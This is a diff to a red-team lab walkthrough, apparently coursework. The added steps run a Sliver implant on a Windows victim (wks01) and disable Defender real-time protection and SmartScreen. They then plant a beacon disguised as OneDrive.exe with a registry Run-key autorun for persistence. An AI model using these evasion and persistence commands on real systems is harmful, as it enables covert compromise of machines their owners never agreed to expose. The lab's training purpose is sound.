@@ -138,4 +138,76 @@ I needed to re-run it from /var/www/html
 
 ![image](https://github.com/user-attachments/assets/737936a1-812c-43f5-b94c-3bc7ca20ce95)
 
-Down
+It worked!
+
+Download ```imp1.exe```
+
+![image](https://github.com/user-attachments/assets/b241c868-c165-4bc9-8713-af3dc140b4fb)
+
+Your web browser may prevent you from downloading this. 
+
+![image](https://github.com/user-attachments/assets/081da326-3287-4227-ade9-51d32476dc45)
+
+If it doesn't work, try it in Firefox
+
+![image](https://github.com/user-attachments/assets/248a62c8-8bd7-4a7e-9355-f8a503dcc54b)
+
+Then run imp1.exe as administrator
+
+![image](https://github.com/user-attachments/assets/d231ae52-8071-4f1a-90a7-06e10b33ac48)
+
+You may get this warning.
+
+![image](https://github.com/user-attachments/assets/822d8f7c-90a9-48ef-a1d7-563db3d9f914)
+
+If so, you may need to temporarily disable real-time protection
+
+![image](https://github.com/user-attachments/assets/47f82d09-9403-44ea-8698-03b757e528db)
+
+This worked!
+
+![image](https://github.com/user-attachments/assets/19369f6c-378f-44ef-b90c-472d79bf1745)
+
+Back on the kali system, open the client window and enter ```sessions``` once again
+
+![image](https://github.com/user-attachments/assets/c6fea79f-40a4-4a45-b8e2-4dc33c3ae8ad)
+
+This is what we are looking for. The session with wks01 has been established!
+
+To interact with this session, enter ```use [ID]```
+
+![image](https://github.com/user-attachments/assets/e9a86a87-7a8e-4893-b287-e8bf3b72f19c)
+
+It will assign a codename to the session
+
+Try running some commands to see if it can process them as wks01.
+
+## Deliverable 3.1# - Submit proof that you have connected to the victim system, this could be by running the “ifconfig” command or anything or your choice (e.g. whoami, ls, etc).
+
+![image](https://github.com/user-attachments/assets/13bebd55-c7f3-43df-8047-f322d913d5b2)
+
+To avoid any issues moving forward, let's disable this Windows SmartScreen. This can be done from your sliver client using the following command:
+
+```execute -o REG ADD "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer" /v SmartScreenEnabled /t REG_SZ /d "Off"```
+
+![image](https://github.com/user-attachments/assets/2e7c5f42-dd6b-4e70-8e7e-7724871e81f1)
+
+# Task #4 – Persistence & Lateral Movement
+
+We will upload the beacon implant we created earlier to the wks01 target and disguise it as "onedrive.exe"
+
+We will use this command:
+
+```upload '/var/www/html/files/beacon1.exe' 'C:\Users\Public\OneDrive.exe'```
+
+![image](https://github.com/user-attachments/assets/312d86fb-49a6-4c6b-82c2-6c2f86ed3d4b)
+
+Now we will add autorun for this .exe to the Windows Registry with the following command:
+
+```execute -o reg add "HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" /V "OneDriveUpdater" /t REG_SZ /F /D "C:\Users\Public\OneDrive.exe"```
+
+![image](https://github.com/user-attachments/assets/5f39dc48-3aa8-49c5-94d3-9fe51e8cafed)
+
+## Deliverable 4.1 - Submit proof that you have both tasks performed successfully.
+
+![image](https://github.com/user-attachments/assets/f3da740b-7d3e-470a-ad69-69d564097757)
